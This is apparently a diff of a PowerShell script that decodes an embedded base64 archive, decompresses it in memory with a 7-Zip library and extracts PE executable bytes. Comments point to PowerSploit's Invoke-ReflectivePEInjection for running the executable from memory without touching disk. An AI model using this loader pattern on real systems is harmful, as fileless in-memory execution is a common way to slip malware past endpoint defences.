@@ -562,21 +562,22 @@ FAoBAF/OAkO7gNsBFQYBACCA/YEAAA==
 #    need external modules `PowerShellMafia/PowerSploit` to be able to run exe from memory (without writing to disk); see comments below this code block
 #    Invoke-ReflectivePEInjection -PEBytes $binReader.ReadByte() -ExeArgs "Arg1 Arg2 Arg3 Arg4"
 
+Add-Type -Path $env:systemroot\system32\WindowsPowerShell\v1.0\SharpSevenZip.dll
 
-Add-Type -path $env:systemroot\system32\WindowsPowerShell\v1.0\SevenZipExtractor.dll
+# SharpSevenZip needs the native 7z.dll to do the actual decompression work
+[SharpSevenZip.SharpSevenZipExtractor]::SetLibraryPath("$env:ProgramFiles\7-zip\7z.dll")
 
 $result = [System.Convert]::FromBase64String($CompressedString)
 
-$zipStream = [System.IO.MemoryStream]::new(($result))
-$szExtractor = New-Object -TypeName SevenZipExtractor.ArchiveFile -ArgumentList @($zipStream, 'sevenzip')
+$zipStream = [System.IO.MemoryStream]::new($result)
+$szExtractor = New-Object -TypeName SharpSevenZip.SharpSevenZipExtractor -ArgumentList @($zipStream)
 
-foreach ($entry in $szExtractor.Entries) {
+foreach ($entry in $szExtractor.ArchiveFileData) {
     $memStream = [System.IO.MemoryStream]::new()
 
-    $entry.Extract($memStream);
-    $PEBytes=  $memstream.ToArray()
+    $szExtractor.ExtractFile($entry.Index, $memStream)
+    $PEBytes = $memStream.ToArray()
 }
-
 #    $szExtractor.Extract("$env:TEMP",$False) # Instead of $env:TEMP, wherever you want the files to go
 
 
